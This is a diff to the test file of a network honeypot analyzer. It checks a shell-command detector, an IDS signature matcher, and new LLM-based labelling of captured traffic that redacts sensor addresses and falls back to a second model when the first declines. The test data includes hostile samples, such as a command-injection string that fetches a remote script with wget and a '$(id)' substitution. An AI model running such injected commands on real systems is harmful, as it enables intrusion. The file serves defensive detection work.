@@ -62,6 +62,46 @@ for _ in range(200):
     assert not flags(tunnel + "".join(chr(random.randrange(256)) for _ in range(300)))
 assert flags(tunnel + "x; wget http://1.2.3.4/a.sh") == ["shell"]
 assert not flags("\x16\x03\x01$(9I\x06\x92") and not flags("\x0b${\xb9\x85\x00:") and flags("a=$(id)") == ["shell"]
+# LLM labelling: sensor address never leaves, only a well-formed answer is accepted, and it can only add an alert.
+import json
+
+import analyzer
+from analyzer import label, llm_parse, llm_request
+cand = lambda: {"hash": "h", "ports": [80], "flags": [], "ids_signatures": [], "count": 1, "ips": ["8.8.8.8"], "sensors": ["s1"],
+                "reasons": ["shell"], "verdict": "", "summary": "", "sample": "GET / HTTP/1.1\r\nHost: 49.13.167.36:80\r\n\r\n"}
+sent = json.dumps(llm_request(cand()))
+assert "49.13.167.36" not in sent and "8.8.8.8" not in sent and "s1" not in sent and "<IP>" in sent
+answer = lambda content: json.dumps({"choices": [{"message": {"content": content}}]})
+assert llm_parse(answer('{"verdict": "scanner", "summary": "x"}')) == ("scanner", "x")
+for bad in ('{"verdict": "benign", "summary": "x"}', '{"verdict": "scanner"}', "not json", None):
+    try:
+        llm_parse(answer(bad))
+        raise AssertionError(bad)
+    except (ValueError, KeyError, TypeError):
+        pass
+posts = []
+def post(body):
+    posts.append(body["model"])
+    return answer(None if body["model"] == analyzer.LLM_MODEL else '{"verdict": "commodity", "summary": "dropper"}')
+analyzer.llm_post = post
+assert analyzer.llm_label(cand()) == ("commodity", "dropper") and posts == [analyzer.LLM_MODEL, analyzer.LLM_FALLBACK]  # declined -> fallback
+analyzer.LLM_FALLBACK = "none"
+assert analyzer.llm_label(cand()) == ("declined", "")
+analyzer.LLM_KEY, replies = "k", iter([("commodity", "a"), ValueError("declined"), ("interesting", "c"), OSError("down"), ("scanner", "never")])
+def fake(c):
+    r = next(replies)
+    if isinstance(r, Exception):
+        raise r
+    return r
+analyzer.llm_label = fake
+cs = [cand() for _ in range(5)]
+label(cs)
+assert [(c["verdict"], c["reasons"]) for c in cs] == [("commodity", ["shell"]), ("", ["shell"]), ("interesting", ["shell", "llm"]),
+                                                      ("", ["shell"]), ("", ["shell"])], cs
+analyzer.LLM_KEY = ""
+label(cs[:1])  # off: no call (the iterator would hand out "scanner")
+assert cs[0]["verdict"] == "commodity"
+print("ok llm")
 print("ok")
 from analyzer import KNOWN_SIG
 assert KNOWN_SIG.search("ET EXPLOIT Apache log4j RCE Attempt (http ldap) (CVE-2021-44228)")
